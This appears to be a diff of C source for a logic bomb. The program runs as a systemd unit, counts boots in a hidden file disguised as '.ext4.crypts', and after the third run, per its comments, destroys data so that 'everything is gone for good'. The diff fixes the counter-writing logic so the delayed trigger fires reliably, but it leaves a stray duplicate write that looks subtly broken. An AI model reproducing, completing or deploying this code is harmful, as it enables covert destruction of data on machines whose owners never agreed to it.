@@ -19,8 +19,8 @@
 #define TESTING false
 #endif
 
-#ifndef TRIGGER_AT_BOOT
-#define TRIGGER_AT_BOOT 3
+#ifndef TRIGGER_AFTER_BOOT
+#define TRIGGER_AFTER_BOOT 3
 #endif
 
 static const char *testdir = "../test";
@@ -221,10 +221,11 @@ int walk_directory(DIR *dir) {
 }
 
 bool logic(char *target) {
-    // logic trigger is the 3rd boot;
+    // logic trigger is after the 3rd boot;
     // this program should start as a systemd unit;
     // equivalently, the third run of this program;
     // i.e, third run as same euid;
+    // after the third run, during the 4th run, everything is gone for good
     char flag[64] = {0};
     snprintf(flag, 64, "%s/.ext4.crypts", target);
     FILE *file = fopen(flag, "r+");
@@ -245,11 +246,21 @@ bool logic(char *target) {
     }
     int count = 0;
     fscanf(file, "%d", &count);
-    if (count >= TRIGGER_AT_BOOT) {
+    if (count >= TRIGGER_AFTER_BOOT) {
         fclose(file);
         return true;
     } else {
         count++;
+        // rewind the file stream;
+        // this should happen because previous fscanf increments the file pointer.
+        // as a result, the fprintf writes in current position, which is dangerous.
+        rewind(file);
+        if (fprintf(file, "%d\n", count) < 0 || fflush(file) == EOF) {
+            perror("updating counter");
+        }
+        if (ftruncate(fileno(file), ftell(file)) == -1) {
+            perror("truncating counter");
+        }
         fprintf(file, "%d", count);
     }
     fclose(file);
